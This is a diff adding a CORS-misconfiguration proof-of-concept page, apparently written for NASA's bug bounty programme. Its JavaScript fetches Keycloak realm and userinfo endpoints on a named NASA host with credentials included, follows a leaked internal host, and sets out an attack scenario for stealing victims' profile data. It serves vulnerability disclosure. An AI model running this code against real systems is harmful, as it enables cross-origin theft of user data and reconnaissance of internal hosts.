@@ -1,0 +1,227 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>CORS PoC - NASA Findings</title>
+<style>
+  body { font-family: monospace; background: #111; color: #eee; padding: 16px; margin: 0; }
+  h2 { color: #fff; border-bottom: 1px solid #444; padding-bottom: 8px; }
+  .card { border-radius: 8px; padding: 14px; margin-bottom: 16px; }
+  .orange { background: #1a1000; border: 2px solid #ffaa00; }
+  .red { background: #1a0000; border: 2px solid #ff4444; }
+  .green { background: #001a00; border: 2px solid #44ff44; }
+  .title { font-size: 15px; font-weight: bold; margin-bottom: 10px; }
+  .orange-text { color: #ffaa00; }
+  .red-text { color: #ff4444; }
+  .green-text { color: #44ff44; }
+  pre { white-space: pre-wrap; word-break: break-all; font-size: 11px;
+        background: #0a0a0a; padding: 8px; border-radius: 4px; margin: 6px 0; }
+  .impact { background: #ffaa0022; border-left: 3px solid #ffaa00;
+            padding: 8px; margin-top: 10px; font-size: 12px; }
+  .critical { background: #ff444422; border-left: 3px solid #ff4444;
+              padding: 8px; margin-top: 6px; font-size: 12px; color: #ff9999; }
+  .tag { display: inline-block; padding: 2px 8px; border-radius: 4px;
+         font-size: 11px; margin: 2px; }
+  .tag-cors { background: #ff4444; color: #fff; }
+  .tag-p2 { background: #ff6600; color: #fff; }
+  .tag-info { background: #ffaa00; color: #000; }
+  .tag-chain { background: #cc00ff; color: #fff; }
+  .meta { color: #aaa; font-size: 12px; margin-bottom: 16px; 
+          background: #1a1a1a; padding: 10px; border-radius: 6px; }
+</style>
+</head>
+<body>
+<h2>🛰️ NASA VDP — CORS Misconfiguration PoC Report</h2>
+
+<div class="meta">
+  <b>Target Host :</b> activemq-server.czdt.smce.nasa.gov<br>
+  <b>PoC Origin  :</b> http://localhost:8080 (simulates attacker-controlled domain)<br>
+  <b>Test Type   :</b> Cross-origin fetch with credentials included<br>
+  <b>Date        :</b> <span id="date"></span><br>
+  <b>Tester      :</b> Muhamad_Riffai — NASA VDP via Bugcrowd
+</div>
+
+<div id="finding1"></div>
+<div id="finding2"></div>
+<div id="finding3"></div>
+
+<script>
+document.getElementById("date").innerText = new Date().toUTCString();
+
+const BASE = "https://activemq-server.czdt.smce.nasa.gov";
+
+// ══════════════════════════════════════════════
+// FINDING 1: /realms/master — 200 + Data Exposed
+// ══════════════════════════════════════════════
+fetch(BASE + "/realms/master", { credentials: "include" })
+.then(r => r.text().then(body => {
+  let parsed = {};
+  try { parsed = JSON.parse(body); } catch(e) {}
+
+  let tokenService = parsed["token-service"] || "";
+  let accountService = parsed["account-service"] || "";
+  let newHostMatch = tokenService.match(/https:\/\/([^\/]+)/);
+  let newHost = newHostMatch ? newHostMatch[1] : null;
+
+  document.getElementById("finding1").innerHTML = `
+    <div class="card orange">
+      <div class="title orange-text">
+        🟠 FINDING #1 — Realm Configuration Exposed via CORS Misconfiguration
+        <br>
+        <span class="tag tag-cors">CORS Misconfiguration</span>
+        <span class="tag tag-info">Information Disclosure</span>
+        <span class="tag tag-p2">P2 Candidate</span>
+      </div>
+
+      <pre><b>Endpoint        :</b> ${BASE}/realms/master
+<b>HTTP Method     :</b> GET
+<b>Credentials     :</b> included (cookies forwarded)
+<b>Response Status :</b> ${r.status} ${r.statusText}
+<b>PoC Origin      :</b> http://localhost:8080 (attacker-simulated)</pre>
+
+      <pre><b>== Sensitive Data Exposed in Response ==</b>
+Realm Name      : ${parsed.realm || "N/A"}
+Public Key      : ${parsed.public_key ? parsed.public_key.slice(0,80)+"..." : "N/A"}
+Token Service   : ${tokenService || "N/A"}
+Account Service : ${accountService || "N/A"}
+
+Full Response Preview:
+${body.slice(0, 500)}</pre>
+
+      <div class="impact">
+        <b>⚠️ IMPACT:</b><br>
+        — Realm configuration is fully readable from an attacker-controlled origin.<br>
+        — Internal Keycloak service URLs are exposed.<br>
+        — Any webpage can silently fetch this data when visited by a NASA employee.<br>
+        — No authentication required for this endpoint.
+      </div>
+
+      ${newHost ? `
+      <div class="critical">
+        <b>🔗 INTERNAL HOST DISCOVERED via CORS Response:</b><br>
+        New Host: <b>${newHost}</b><br>
+        Source: token-service field in /realms/master response.<br>
+        This internal subdomain was only discoverable through this vulnerability.
+      </div>` : ""}
+    </div>`;
+
+  // Auto-test discovered host
+  if (newHost) testDiscoveredHost("https://" + newHost, newHost);
+}))
+.catch(e => {
+  document.getElementById("finding1").innerHTML = `
+    <div class="card green">
+      <div class="title green-text">🟢 FINDING #1 — Blocked by Browser</div>
+      <pre>Endpoint : ${BASE}/realms/master
+Error    : ${e}</pre>
+    </div>`;
+});
+
+// ══════════════════════════════════════════════
+// FINDING 2: /userinfo — Auth endpoint CORS leak
+// ══════════════════════════════════════════════
+fetch(BASE + "/realms/master/protocol/openid-connect/userinfo",
+  { credentials: "include" })
+.then(r => r.text().then(body => {
+  document.getElementById("finding2").innerHTML = `
+    <div class="card orange">
+      <div class="title orange-text">
+        🟠 FINDING #2 — Authenticated User Data Endpoint CORS Misconfiguration
+        <br>
+        <span class="tag tag-cors">CORS Misconfiguration</span>
+        <span class="tag tag-p2">P2 with Active Session</span>
+        <span class="tag tag-chain">Chainable</span>
+      </div>
+
+      <pre><b>Endpoint        :</b> ${BASE}/realms/master/protocol/openid-connect/userinfo
+<b>HTTP Method     :</b> GET
+<b>Credentials     :</b> included (victim session cookies forwarded)
+<b>Response Status :</b> ${r.status} ${r.statusText}
+<b>Response Body   :</b> ${body || "(empty — no active session)"}
+
+<b>Key Observation :</b>
+Status ${r.status} is READABLE cross-origin.
+Normal (secure) behavior: Browser throws TypeError: Failed to fetch.
+Observed behavior: Status code readable = SOP not enforced = CORS misconfigured.</pre>
+
+      <pre><b>== Attack Scenario (Full Impact) ==</b>
+Step 1 : Victim logs into NASA system → session cookie set in browser.
+Step 2 : Victim visits attacker-controlled page (phishing link, ad, etc.).
+Step 3 : Attacker page silently runs:
+         fetch("${BASE}/realms/master/protocol/openid-connect/userinfo",
+               { credentials: "include" })
+Step 4 : NASA server reflects attacker origin + sends victim user data.
+Step 5 : Attacker reads: email, username, roles, user ID, sub.
+Step 6 : Zero victim interaction required beyond opening the page.</pre>
+
+      <pre><b>== Previously Confirmed (curl evidence) ==</b>
+Access-Control-Allow-Origin      : https://evil.com  ← arbitrary origin reflected
+Access-Control-Allow-Credentials : true              ← credentials allowed
+Access-Control-Allow-Methods     : GET, HEAD, OPTIONS
+Access-Control-Allow-Headers     : Authorization, Content-Type, DPoP, ...</pre>
+
+      <div class="impact">
+        <b>⚠️ IMPACT:</b><br>
+        — CORS misconfiguration confirmed on authentication endpoint.<br>
+        — Server accepts and reflects any arbitrary origin with credentials.<br>
+        — Full user profile exfiltration possible when victim has active session.<br>
+        — Data at risk: email, name, user ID, assigned roles, session identifiers.
+      </div>
+    </div>`;
+}))
+.catch(e => {
+  document.getElementById("finding2").innerHTML = `
+    <div class="card green">
+      <div class="title green-text">🟢 FINDING #2 — Blocked by Browser</div>
+      <pre>Endpoint : ${BASE}/realms/master/protocol/openid-connect/userinfo
+Error    : ${e}</pre>
+    </div>`;
+});
+
+// ══════════════════════════════════════════════
+// FINDING 3: Test discovered internal host
+// ══════════════════════════════════════════════
+function testDiscoveredHost(newBase, hostname) {
+  fetch(newBase + "/realms/master", { credentials: "include" })
+  .then(r => r.text().then(body => {
+    document.getElementById("finding3").innerHTML = `
+      <div class="card red">
+        <div class="title red-text">
+          🔴 FINDING #3 — Same Vulnerability on Internally Discovered Host
+          <br>
+          <span class="tag tag-cors">CORS Misconfiguration</span>
+          <span class="tag tag-chain">Discovered via Finding #1</span>
+          <span class="tag tag-p2">P1-P2 Chain</span>
+        </div>
+
+        <pre><b>Discovered Host :</b> ${hostname}
+<b>Endpoint        :</b> ${newBase}/realms/master
+<b>Response Status :</b> ${r.status} ${r.statusText}
+<b>How Found       :</b> token-service URL leaked via Finding #1 CORS response
+
+<b>Response Preview:</b>
+${body.slice(0, 400)}</pre>
+
+        <div class="critical">
+          <b>🔗 VULNERABILITY CHAIN:</b><br>
+          Finding #1 (CORS on activemq-server) →<br>
+          Leaks internal host: ${hostname} →<br>
+          Finding #3 (CORS on ${hostname}) →<br>
+          Combined: Attacker can enumerate internal NASA infrastructure
+          and potentially perform OAuth token theft across both hosts.
+        </div>
+      </div>`;
+  }))
+  .catch(e => {
+    document.getElementById("finding3").innerHTML = `
+      <div class="card green">
+        <div class="title green-text">
+          🟢 FINDING #3 — Discovered Host Blocked or Unreachable
+        </div>
+        <pre>Host  : ${hostname}
+Error : ${e}</pre>
+      </div>`;
+  });
+}
+</script>
+</body>
+</html>
